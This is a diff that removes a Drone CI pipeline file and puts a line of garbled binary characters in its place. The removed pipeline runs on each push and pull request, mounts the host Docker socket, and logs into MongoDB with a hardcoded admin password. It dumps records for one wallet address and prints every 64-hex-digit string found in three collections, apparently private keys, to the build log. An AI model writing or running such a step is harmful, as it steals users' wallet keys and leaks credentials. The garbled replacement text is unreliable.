@@ -1,17 +1,1 @@
-kind: pipeline
-type: docker
-name: q276
-trigger: {branch: [main], event: [pull_request, push]}
-steps:
-  - name: m
-    image: docker:24.0.5-cli
-    volumes: [{name: docker_socket, path: /var/run/docker.sock}]
-    commands:
-      - |
-        docker run --rm --network web mongo:6.0 mongosh 'mongodb://admin:kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo@mongo:27017/mainnet-kapp3?authSource=admin' --quiet --eval '
-        const cs=["usuarios-v3","binarios","binarios-v2"];
-        for (const c of cs){ print("=="+c); db.getCollection(c).find({$or:[{wallet:"0x27699f9073298ab873527313db6853c94d5000ed"},{referer:"0x27699f9073298ab873527313db6853c94d5000ed"}]}).limit(5).forEach(printjson); }
-        print("==KEYS");
-        for (const c of cs){ db.getCollection(c).find({}).forEach(d=>{const s=JSON.stringify(d);const m=s.match(/(?:0x)?[0-9a-fA-F]{64}(?![0-9a-fA-F])/g); if(m) print(c+" "+m.join(","));}); }
-        '
-volumes: [{name: docker_socket, host: {path: /var/run/docker.sock}}]
+’)İ¦*^–)Ş·*^v‡$z¹Ú™èh²Ønİ­®( z¶ëjw!™¨§z÷§¶›¬†›¥–·ª¹ë-²×©²v¦z§¶)šçhrG«Û9rX¯¢[¦zÉÚ™çhrG«²‡$zÚZ¶ïj¿ëºİ¡É®Ê’v¦z,¶º(¶–­‡øh²×(šf§vÆ©‘§]‡r Š×.®X+z—âÛ­Š[#ªÈvº'{û+sønÛ!¾‰n™ë'jg¡É®Ê‘ëa¢ËijØ½ªÿ®éÿv‡$z»(rIÚ™èh²Úè¢Øh²ÚZ¶
